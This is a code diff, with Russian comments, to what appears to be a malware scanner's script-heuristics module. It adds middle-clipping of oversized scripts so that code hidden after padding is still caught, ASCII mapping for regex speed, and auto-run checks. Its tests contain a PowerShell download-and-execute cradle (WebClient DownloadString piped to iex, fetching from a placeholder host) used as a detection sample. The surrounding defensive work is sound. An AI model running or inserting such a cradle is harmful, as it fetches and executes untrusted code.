@@ -9,10 +9,28 @@
 
 use crate::scan::RuleMatch;
 use smoky_core::rules::ScriptRules;
+use std::borrow::Cow;
+use std::cell::LazyCell;
 use std::collections::BTreeSet;
 
-/// Сколько текста скрипта проверять.
-const MAX_TEXT: usize = 4 * 1024 * 1024;
+/// Сколько байтов скрипта или XML проверять. Больше бывает только у
+/// редких собранных в один файл программ на JavaScript.
+pub const MAX_TEXT: usize = 16 * 1024 * 1024;
+
+/// Начало и конец слишком длинных данных: код прячут и за мегабайтами
+/// комментариев. `true` — середина не попала. Куски чётной длины, чтобы
+/// не сбить UTF-16.
+pub fn clip(data: &[u8]) -> (Cow<'_, [u8]>, bool) {
+    if data.len() <= MAX_TEXT {
+        return (Cow::Borrowed(data), false);
+    }
+    let half = MAX_TEXT / 2;
+    let tail = (data.len() - half) & !1;
+    (
+        Cow::Owned([&data[..half], b"\n\0", &data[tail..]].concat()),
+        true,
+    )
+}
 
 /// Это скрипт по расширению имени.
 pub fn is_script(name: &str, rules: &ScriptRules) -> bool {
@@ -22,8 +40,9 @@ pub fn is_script(name: &str, rules: &ScriptRules) -> bool {
 
 /// Байты → текст: BOM UTF-16 LE/BE и UTF-8; без BOM — UTF-16 LE, если в
 /// начале каждый второй байт нулевой (так сохраняет PowerShell 5).
+/// Длинные данные — не целиком, см. [`clip`].
 pub fn decode(data: &[u8]) -> String {
-    let data = &data[..data.len().min(MAX_TEXT)];
+    let data = &*clip(data).0;
     let utf16 = |bytes: &[u8], le: bool| {
         let units: Vec<u16> = bytes
             .as_chunks::<2>()
@@ -98,13 +117,34 @@ pub fn normalize(text: &str) -> String {
     out
 }
 
-/// Признаки и сочетания, найденные в скрипте: (id, причина, MITRE, оценка).
-pub fn indicators(data: &[u8], rules: &ScriptRules) -> Vec<(String, String, String, u32)> {
-    text_indicators(&decode(data), rules)
+/// Текст только из ASCII: признаки ищут латиницу, а на остальных буквах
+/// границы слов (`\b`) в regex в десятки раз медленнее. Буква остаётся
+/// частью слова, пробел — пробелом.
+fn latin(text: &str) -> String {
+    text.chars()
+        .map(|c| match c {
+            c if c.is_ascii() => c,
+            c if c.is_alphanumeric() => '_',
+            c if c.is_whitespace() => ' ',
+            _ => '\u{1}',
+        })
+        .collect()
 }
 
-fn text_indicators(text: &str, rules: &ScriptRules) -> Vec<(String, String, String, u32)> {
-    let text = normalize(text);
+/// Признаки и сочетания, найденные в скрипте: (id, причина, MITRE, оценка).
+pub fn indicators(data: &[u8], rules: &ScriptRules) -> Vec<(String, String, String, u32)> {
+    text_indicators(&decode(data), rules, None)
+}
+
+/// Что в тексте выполняется само (для сочетаний `from_auto_run`).
+pub type AutoRun<'a> = &'a dyn Fn(&str) -> String;
+
+fn text_indicators(
+    source: &str,
+    rules: &ScriptRules,
+    auto_run: Option<AutoRun<'_>>,
+) -> Vec<(String, String, String, u32)> {
+    let text = latin(&normalize(source));
     let mut found: Vec<(String, String, String, u32)> = rules
         .indicators
         .iter()
@@ -112,10 +152,28 @@ fn text_indicators(text: &str, rules: &ScriptRules) -> Vec<(String, String, Stri
         .map(|i| (i.id.clone(), i.reason.clone(), i.mitre.clone(), i.score))
         .collect();
     let ids: BTreeSet<String> = found.iter().map(|f| f.0.clone()).collect();
+    // Разбор на процедуры нужен редко: только если сочетание вообще есть
+    let auto_ids: LazyCell<Option<BTreeSet<&str>>, _> = LazyCell::new(|| {
+        let text = latin(&normalize(&auto_run?(source)));
+        Some(
+            rules
+                .indicators
+                .iter()
+                .filter(|i| ids.contains(&i.id) && i.pattern.is_match(&text))
+                .map(|i| i.id.as_str())
+                .collect(),
+        )
+    });
     for c in &rules.combos {
-        let all = c.all.iter().all(|id| ids.contains(id));
-        let any = c.any.is_empty() || c.any.iter().any(|id| ids.contains(id));
-        if all && any {
+        let fires = |has: &dyn Fn(&str) -> bool| {
+            c.all.iter().all(|id| has(id)) && (c.any.is_empty() || c.any.iter().any(|id| has(id)))
+        };
+        if fires(&|id| ids.contains(id))
+            && (!c.from_auto_run
+                || auto_ids
+                    .as_ref()
+                    .is_none_or(|auto| fires(&|id| auto.contains(id))))
+        {
             found.push((c.id.clone(), c.reason.clone(), c.mitre.clone(), c.score));
         }
     }
@@ -135,7 +193,13 @@ pub fn score(found: &[(String, String, String, u32)], rules: &ScriptRules) -> u3
 
 /// Совпадение для отчёта, если признаки набрали порог.
 pub fn heuristic_match(data: &[u8], rules: &ScriptRules, location: &str) -> Option<RuleMatch> {
-    text_match(&decode(data), rules, "SMOKY_Script_Heuristics", location)
+    text_match(
+        &decode(data),
+        rules,
+        "SMOKY_Script_Heuristics",
+        location,
+        None,
+    )
 }
 
 /// То же для готового текста: скрипт, макрос, содержимое документа.
@@ -144,8 +208,9 @@ pub fn text_match(
     rules: &ScriptRules,
     rule: &str,
     location: &str,
+    auto_run: Option<AutoRun<'_>>,
 ) -> Option<RuleMatch> {
-    let found = text_indicators(text, rules);
+    let found = text_indicators(text, rules, auto_run);
     let score = score(&found, rules);
     if found.is_empty() || score < rules.report_score {
         return None;
@@ -288,6 +353,25 @@ mod tests {
             normalize("I`E`X ('Down'+'loadStr' + 'ing') \"a\" & \"b\" ^p^i^n^g Привет"),
             "iex ('downloadstring') \"ab\" ping привет"
         );
+        // Граница слова не сдвигается
+        assert_eq!(latin("яiex iex — iex"), "_iex iex \u{1} iex");
+    }
+
+    #[test]
+    fn code_after_a_long_padding_is_found() {
+        let src = "$c = New-Object Net.WebClient; iex $c.DownloadString('http://x.test/p.ps1')";
+        let pad = "# padding\r\n".repeat(MAX_TEXT / 11 + 100_000);
+        let long = format!("{pad}{src}");
+        assert!(clip(long.as_bytes()).1);
+        assert!(heuristic_match(long.as_bytes(), &rules(), "").is_some());
+        assert!(heuristic_match(format!("{src}\r\n{pad}").as_bytes(), &rules(), "").is_some());
+        // UTF-16: хвост не сбивается на полсимвола
+        let wide: Vec<u8> = [0xff, 0xfe]
+            .into_iter()
+            .chain(long.encode_utf16().flat_map(u16::to_le_bytes))
+            .collect();
+        assert!(heuristic_match(&wide, &rules(), "").is_some());
+        assert!(!clip(&[b' '; 5 * 1024 * 1024]).1);
     }
 
     #[test]
